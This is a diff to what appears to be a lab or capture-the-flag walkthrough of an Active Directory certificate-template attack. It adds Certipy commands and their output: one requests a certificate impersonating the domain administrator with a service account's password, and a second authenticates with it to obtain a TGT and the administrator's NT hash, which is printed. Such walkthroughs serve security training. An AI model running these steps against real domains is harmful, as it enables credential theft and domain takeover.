@@ -201,6 +201,34 @@ Certificate Templates
 
 ```
 certipy-ad req -u 'svc_ca@WELCOME.local' -p 'newP@ssword2022' -dc-ip '10.0.30.53' -target 'DC01.WELCOME.LOCAL' -ca 'WELCOME-CA' -template 'Welcome-Template' -upn 'administrator@WELCOME.local' -sid 'S-1-5-21-141921413-1529318470-1830575104-500'
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Requesting certificate via RPC
+[*] Request ID is 22
+[*] Successfully requested certificate
+[*] Got certificate with UPN 'administrator@WELCOME.local'
+[*] Certificate object SID is 'S-1-5-21-141921413-1529318470-1830575104-500'
+[*] Saving certificate and private key to 'administrator.pfx'
+[*] Wrote certificate and private key to 'administrator.pfx'
+
 
 ```
 
+### Get administrator hash
+
+```
+certipy-ad auth -pfx administrator.pfx -dc-ip "$IP"
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Certificate identities:
+[*]     SAN UPN: 'administrator@WELCOME.local'
+[*]     SAN URL SID: 'S-1-5-21-141921413-1529318470-1830575104-500'
+[*] Using principal: 'administrator@welcome.local'
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saving credential cache to 'administrator.ccache'
+[*] Wrote credential cache to 'administrator.ccache'
+[*] Trying to retrieve NT hash for 'administrator'
+[*] Got hash for 'administrator@welcome.local': aad3b435b51404eeaad3b435b51404ee:0cf1b799460a39c852068b7c0574677a
+
+```
